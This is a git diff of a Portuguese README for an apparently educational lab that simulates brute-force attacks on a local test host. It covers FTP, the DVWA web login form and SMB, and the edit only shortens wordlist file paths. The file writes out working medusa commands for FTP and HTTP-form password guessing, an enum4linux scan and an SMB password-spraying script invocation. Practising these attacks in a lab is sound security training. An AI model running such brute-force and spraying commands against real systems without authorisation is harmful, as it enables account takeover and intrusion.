@@ -10,12 +10,12 @@ Simulação de ataques de força bruta em FTP, formulário web (DVWA) e SMB (pas
 ## Cenário 1 — Força bruta em FTP
 
 ```bash
-medusa -h 192.168.56.103 -U wordlists/users.txt -P wordlists/passwords.txt -M ftp
+medusa -h 192.168.56.103 -U users.txt -P passwords.txt -M ftp
 ```
 ## Cenário 2 — Formulário web (DVWA)
 
 ```bash
-medusa -h 192.168.56.103 -U wordlists/users.txt -P wordlists/passwords.txt -M http \
+medusa -h 192.168.56.103 -U users.txt -P passwords.txt -M http \
   -m DIR:/dvwa/vulnerabilities/brute/ \
   -m FORM:"username=^USER^&password=^PASS^&Login=Login" \
   -m DENY_SIGNAL:"Username and/or password incorrect" \
@@ -31,7 +31,7 @@ enum4linux -a 192.168.56.103
 Spraying:
 ```bash
 chmod +x scripts/smb_spray.sh
-./scripts/smb_spray.sh 192.168.56.103 wordlists/users_enumerados.txt
+./scripts/smb_spray.sh 192.168.56.103 users_enumerados.txt
 ```
 ## Arquivos importantes
 [users.txt](https://github.com/user-attachments/files/36063396/users.txt)
